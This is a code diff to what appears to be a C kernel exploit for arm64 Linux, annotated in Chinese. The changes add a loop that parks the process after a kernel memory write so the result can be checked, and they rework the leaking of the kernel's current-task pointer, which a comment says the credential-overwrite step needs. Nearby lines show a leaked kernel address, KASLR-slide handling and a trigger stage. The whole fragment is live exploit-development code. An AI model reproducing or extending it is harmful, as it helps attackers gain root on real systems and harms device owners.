@@ -3192,6 +3192,10 @@ static int run_stage(uint64_t pc, uint64_t right)
     { char _b[80]; snprintf(_b, sizeof _b, "stamp-done ret=%d rr=%d errno=%d off=0x%x lock=%llx",
                             g_stamp_ret, g_stamp_rr, g_stamp_errno, g_soff_base,
                             (unsigned long long)g_lock); mark(_b); }
+    if (getenv("G12_PARK_AFTER_WRITE")) {   /* ★A393: 写完后驻留，供外部读取验证（避开退出路径的延迟崩） */
+        mark("park-after-write");
+        for (;;) __asm__ __volatile__("yield" ::: "memory");
+    }
     if (getenv("G12_SKIP_TRIGGER"))   /* ★A177: 只让 sched_setattr 驱 walk，跳过 H_B 触发 */ {   /* ★2605: QEMU 里必须跑 trigger，禁用此早退 */ meas_stop(); mark("no-trigger: exiting"); return 0; }
     { char _p[64]; int _fd; snprintf(_p, sizeof _p, "/proc/self/task/%d", (int)g_tid_w);
       _fd = open(_p, O_RDONLY);
@@ -3368,7 +3372,9 @@ int main(int argc, char **argv)
      * x25==x20 cross-check) is authoritative and repeats exactly:
      *   0xffffffd5cdcba280 hits=62/91 x25==x20 35
      * and v1 stays as the last resort. */
-    if (getenv("G12_SKIP_SLIDE")) { g_cur = 0; }   /* ★A378 */
+    if (getenv("G12_SKIP_SLIDE")) {                 /* ★A390: 只跳 slide，仍要 g_task（cred 步骤需要） */
+        if (getenv("G12_TASK_FROM_CUR")) { if (!leak_current_v2()) leak_current_v5(); }
+    }
     else if (!leak_current_v4()) {     /* 2161: c1q 的 getuid x8 采样（OFF_SYS_GETUID 已本地化） */
     if (!leak_current_v2()) {
         if (!leak_current()) {
